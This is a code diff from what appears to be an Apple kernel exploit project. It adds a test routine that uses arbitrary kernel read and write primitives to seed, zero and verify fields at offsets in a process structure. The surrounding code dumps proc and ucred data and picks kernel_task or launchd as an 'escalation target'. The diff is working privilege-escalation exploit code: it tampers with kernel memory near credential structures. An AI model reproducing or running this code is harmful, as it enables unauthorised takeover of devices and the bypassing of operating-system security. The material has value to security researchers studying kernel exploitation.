@@ -1692,11 +1692,64 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         }
 
         [self writeRunLog:@"DUMP_SYNC COMPLETE"];
+
+        // --- NATIVE ZERO CARRIER TEST ---
+        // v96: test the real zero64 carrier (bypasses daemon->write64Max redirect).
+        // Write 0x4141414141414141 to proc+0x550 first (via F2-B, proven to work),
+        // then use native zero64 to zero it, then read back.
+        // Also test native zero64 on proc+0x558 (8 mod 16) to check alignment.
+        uint64_t pattern = 0x4141414141414141ULL;
+        [self writeRunLog:@"ZERO_NATIVE_SYNC BEGIN"];
+
+        // Seed proc+0x550 with pattern via F2-B (proven)
+        krw_kwrite64_f2b(p + 0x550, pattern);
+        uint64_t check550 = 0xDEAD;
+        krw_kreadbuf(p + 0x550, &check550, sizeof(check550));
+        [self writeRunLog:[NSString stringWithFormat:
+            @"ZERO_NATIVE_SYNC SEED550 val=%#llx (expect %#llx)", check550, pattern]];
+
+        // Read baseline for proc+0x558
+        uint64_t base558 = 0xDEAD;
+        krw_kreadbuf(p + 0x558, &base558, sizeof(base558));
+        [self writeRunLog:[NSString stringWithFormat:
+            @"ZERO_NATIVE_SYNC BASE558 val=%#llx", base558]];
+
+        // Activate native zero carrier
+        gForceNativeZero = YES;
+
+        // Test 1: native zero64 on proc+0x550 (16-aligned)
+        [self writeRunLog:[NSString stringWithFormat:
+            @"ZERO_NATIVE_SYNC FIRE550 addr=%#llx (16-aligned)", p + 0x550]];
+        int z1 = krw_kzero64(p + 0x550);
+        [self writeRunLog:[NSString stringWithFormat:@"ZERO_NATIVE_SYNC Z550 status=%d", z1]];
+        uint64_t after550 = 0xDEAD;
+        krw_kreadbuf(p + 0x550, &after550, sizeof(after550));
+        BOOL zero550ok = (z1 == 0 && after550 == 0);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"ZERO_NATIVE_SYNC V550 val=%#llx match=%d", after550, zero550ok ? 1 : 0]];
+
+        // Test 2: native zero64 on proc+0x558 (8 mod 16)
+        [self writeRunLog:[NSString stringWithFormat:
+            @"ZERO_NATIVE_SYNC FIRE558 addr=%#llx (8 mod 16)", p + 0x558]];
+        int z2 = krw_kzero64(p + 0x558);
+        [self writeRunLog:[NSString stringWithFormat:@"ZERO_NATIVE_SYNC Z558 status=%d", z2]];
+        uint64_t after558 = 0xDEAD;
+        krw_kreadbuf(p + 0x558, &after558, sizeof(after558));
+        BOOL zero558ok = (z2 == 0 && after558 == 0);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"ZERO_NATIVE_SYNC V558 val=%#llx (baseline=%#llx) match=%d",
+            after558, base558, zero558ok ? 1 : 0]];
+
+        gForceNativeZero = NO;
+
+        [self writeRunLog:[NSString stringWithFormat:
+            @"ZERO_NATIVE_SYNC DONE z550=%d z558=%d",
+            zero550ok ? 1 : 0, zero558ok ? 1 : 0]];
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b DUMP proc=%#llx ucred=%#llx (v96: cartography)",
+        @"B1b DUMP+ZERO proc=%#llx ucred=%#llx (v96: cartography+native zero)",
         p, myUcred]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
